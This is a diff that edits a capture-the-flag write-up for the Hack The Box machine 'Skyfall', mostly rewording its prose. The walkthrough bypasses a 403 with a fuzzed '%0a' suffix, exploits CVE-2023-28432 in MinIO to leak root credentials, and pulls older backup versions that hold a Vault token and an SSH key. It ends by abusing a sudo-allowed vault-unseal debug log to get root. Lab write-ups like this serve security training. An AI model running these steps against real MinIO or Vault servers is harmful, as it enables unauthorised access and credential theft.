@@ -6,6 +6,8 @@ thumbnail: https://labs.hackthebox.com/storage/avatars/e43c6cdfe71e56188e5c2c4f3
 active: false
 ---
 
+Skyfall is an Insane Linux box built around a MinIO object storage backend and a HashiCorp Vault server. The chain runs from a 403 bypass that leaks internal credentials, through versioned S3 objects that give up an SSH key and a Vault token, to a misconfigured `vault-unseal` binary that hands over root.
+
 # Enumeration
 
 Start with a basic nmap scan:
@@ -31,16 +33,15 @@ PORT   STATE SERVICE REASON  VERSION
 Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel
 ```
 
-Upon going to [http://skyfall.htb/](http://skyfall.htb/) you'll find a link to try out the demo: [http://demo.skyfall.htb/](http://demo.skyfall.htb/)
+The homepage links to a live demo at [http://demo.skyfall.htb/](http://demo.skyfall.htb/).
 
-It's a cloud file storage dashboard, theres a couple of things to interact with but we see this on the dashboard:
+The demo is a cloud file storage dashboard. There are a few things to click around with, but the dashboard itself gives the first hint:
 
-![](/images/htb/skyfall/dashboardHint.png)
+![The demo dashboard's task list, with "Assess Minio Storage Security" among the open tasks](/images/htb/skyfall/dashboardHint.png)
 
-We can see that one of the tasks is assessing "Minio" storage security, MinIO is a storage bucket solution. Along with this theres also a "MinIO Metrics" page we can nav to.
-The page returns a 403, thought this was weird. After attempting common vulnerabilities on the main inputs, I went and researched into bypassing this 403.
+One of the listed tasks is assessing the security of "Minio" storage, and MinIO (an S3-compatible object storage server) turns out to be the theme of the whole box. The dashboard also has a "MinIO Metrics" page, but it returns a 403. The usual vulnerabilities on the main inputs went nowhere, so I went looking for a way around that 403 instead.
 
-After trying basic samples, we can move onto ffuf to fuzz common bypasses. After trying some wordlists, we can make a wordlist of out `/seclists/fuzzing/403/403.md`
+The common bypass tricks did nothing by hand, so the next step is fuzzing them with ffuf. The payloads in seclists' `Fuzzing/403/403.txt` make a good wordlist for this:
 
 ```sh
 $ ffuf -u http://demo.skyfall.htb/metricsFUZZ -request req -w /usr/share/wordlists/seclists/Fuzzing/403/403.txt
@@ -51,14 +52,13 @@ $ ffuf -u http://demo.skyfall.htb/metricsFUZZ -request req -w /usr/share/wordlis
 
 # MinIO
 
-So now we can visit `http://demo.skyfall.htb/metrics%0a`, it lists off configuration details and some other MinIO nodes available.
-Most noteably a version number (`2023-03-13T19:46:17z`) and an api url: [http://prd23-s3-backend.skyfall.htb/minio/v2/metrics/cluster](http://prd23-s3-backend.skyfall.htb/minio/v2/metrics/cluster)
+A trailing `%0a` (a URL-encoded newline) slips past the filter, so `http://demo.skyfall.htb/metrics%0a` now loads. It lists the node's configuration and the other MinIO nodes in the cluster. The useful parts are a version string (`2023-03-13T19:46:17z`) and the backend API URL: [http://prd23-s3-backend.skyfall.htb/minio/v2/metrics/cluster](http://prd23-s3-backend.skyfall.htb/minio/v2/metrics/cluster)
 
-![](/images/htb/skyfall/minioMetrics.png)
+![The metrics output, showing the MinIO version string and the prd23-s3-backend endpoint URL](/images/htb/skyfall/minioMetrics.png)
 
-With my original testing I visited the "URL Fetch" page, I wasn't able to get it to fetch any local files however we can use this input to interact with the MinIO nodes.. but there's no data leakage.
+I first spent time on the "URL Fetch" page. It won't pull local files, and while it will talk to the MinIO nodes, nothing leaks through it. The version string is the better lead.
 
-After reading the docs and looking online, we can find a `CVE-2023-28432` POC, if you post to `/minio/bootstrap/v1/verify` with empty data it'll respond with some credentials.
+That version is old enough to be vulnerable to `CVE-2023-28432`. A POST to `/minio/bootstrap/v1/verify` with an empty body makes the server dump its environment, root credentials included:
 
 - `MINIO_ROOT_USER`: 5GrE1B2YGGyZzNHZaIww
 - `MINIO_ROOT_PASSWORD`: GkpjkmiVmpFuL2d3oRx0
@@ -90,7 +90,7 @@ Content-Type: application/x-www-form-urlencoded
 }
 ```
 
-Now install `mc` binary from MinIO
+Grab MinIO's `mc` client:
 
 ```bash
 wget https://dl.min.io/client/mc/release/linux-amd64/mc
@@ -98,13 +98,13 @@ chmod +x mc
 sudo mv mc /usr/local/bin/
 ```
 
-Add an alias with the credentials
+Register an alias with the leaked credentials:
 
 ```bash
 mc alias set skyfall http://prd23-s3-backend.skyfall.htb/ 5GrE1B2YGGyZzNHZaIww GkpjkmiVmpFuL2d3oRx0
 ```
 
-And now we can dig around, `askyy` is the only user with extra files.
+Now the buckets are open to browse. Each user has their own, and `askyy` is the only one holding anything:
 
 ```bash
 $ mc ls skyfall
@@ -124,13 +124,13 @@ $ mc ls skyfall/askyy
 $ mc cp skyfall/askyy/home_backup.tar.gz ~/htb/skyfall/home_backup.tar.gz
 ```
 
-This backup stands out of course, but theres no important data it seems..
+The backup is the obvious thing to grab, but the current copy holds nothing useful.
 
-After research we find something promising called `evil_minio`, a patched mc binary which can be updated through mc using an external link. Giving us a backdoor.
+`evil_minio` looked promising here: a patched `mc` binary you can push as a fake update to backdoor the client.
 
-This sadly might of been a rabbit hole.
+It was a rabbit hole.
 
-Going back we can instead check to see if theres more versions of home_backup that askyy might of saved, there is.
+Backing up, the better move is to check whether askyy left older versions of the backup. MinIO keeps object versions, and there are a few:
 
 ```sh
 $ mc ls --versions skyfall/askyy
@@ -143,14 +143,14 @@ $ mc cp --version-id 2b75346d-2a47-4203-ab09-3c9f878466b8 skyfall/askyy/home_bac
 $ mc cp --version-id 3c498578-8dfe-43b7-b679-32a3fe42018f skyfall/askyy/home_backup.tar.gz ~/htb/skyfall/askyy/home_backupV1.tar.gz
 ```
 
-In v2 inside of `.bashrc` we find this:
+Version 2 carries a `.bashrc` with a Vault address and token:
 
 ```sh
 export VAULT_API_ADDR="http://prd23-vault-internal.skyfall.htb"
 export VAULT_TOKEN="hvs.CAESIJlU9JMYEhOPYv4igdhm9PnZDrabYTobQ4Ymnlq1qY-LGh4KHGh2cy43OVRNMnZhakZDRlZGdGVzN09xYkxTQVE"
 ```
 
-And in v1 we find an ssh key for `askyy@skyfall.htb`.
+Version 1 carries an SSH private key for `askyy@skyfall.htb`:
 
 ```sh
 -----BEGIN OPENSSH PRIVATE KEY-----
@@ -196,9 +196,9 @@ r5CqjUuqs9QHv+GGNl/r2ydAdCY=
 
 # Vault
 
-We need the `vault` binary from hashicorp.
+This part needs HashiCorp's `vault` binary.
 
-Export variables:
+Point it at the server using the token from the backup:
 
 ```sh
 export VAULT_API_ADDR="http://prd23-vault-internal.skyfall.htb"
@@ -206,8 +206,7 @@ export VAULT_TOKEN="hvs.CAESIJlU9JMYEhOPYv4igdhm9PnZDrabYTobQ4Ymnlq1qY-LGh4KHGh2
 export VAULT_ADDR="http://prd23-vault-internal.skyfall.htb"
 ```
 
-After poking around and reading the docs, we learn of a way to ssh into the machine.
-You're able to ssh using a OTP, but you also need to provide a role. We can find the roles like so:
+Vault can issue a one-time password for SSH, which is enough to log in, but it wants a role name alongside the token. List the roles:
 
 ```sh
 $ vault list ssh/roles
@@ -217,7 +216,7 @@ admin_otp_key_role
 dev_otp_key_role
 ```
 
-Finally we can ssh in:
+Then request an OTP for the dev role and SSH in:
 
 ```sh
 $ vault ssh -mode=otp -role=dev_otp_key_role askyy@skyfall.htb
@@ -226,7 +225,7 @@ askyy@skyfall:~$
 
 # Root
 
-If we run `sudo -l` we get:
+Checking what askyy can run with sudo:
 
 ```sh
 $ sudo -l
@@ -235,7 +234,7 @@ User askyy may run the following commands on skyfall:
     (ALL : ALL) NOPASSWD: /root/vault/vault-unseal -c /etc/vault-unseal.yaml
 ```
 
-If we run with `-dv` (debug, verbose)
+The rule allows a `vault-unseal` binary with a `-[vhd]+` flag group, so run it with `-dv` for debug and verbose output:
 
 ```sh
 $ sudo /root/vault/vault-unseal -c /etc/vault-unseal.yaml -dv
@@ -248,7 +247,7 @@ $ sudo /root/vault/vault-unseal -c /etc/vault-unseal.yaml -dv
 [+] Vault sealed: false
 ```
 
-it'll create `/home/askyy/debug.log` which we don't have permission to read. We can then just create our own debug.log and chown it.
+That writes to `/home/askyy/debug.log`, which we can't read. The fix is to create the log ourselves first so askyy owns it, then run the tool again and read what it appends:
 
 ```bash
 $ touch debug.log
@@ -268,13 +267,13 @@ $ cat debug.log
 2024/02/07 17:48:21 Vault sealed: false
 ```
 
-Now we have a new vault token. We can update our namespace and the token:
+The verbose log leaks the Vault master token. Swap it in:
 
 ```sh
 export VAULT_TOKEN="hvs.I0ewVsmaKU1SwVZAKR3T0mmG"
 ```
 
-Finally ssh into root using the other vault role:
+With the master token, request an OTP for the admin role and SSH in as root:
 
 ```sh
 $ vault ssh -role admin_otp_key_role -mode otp root@skyfall.htb
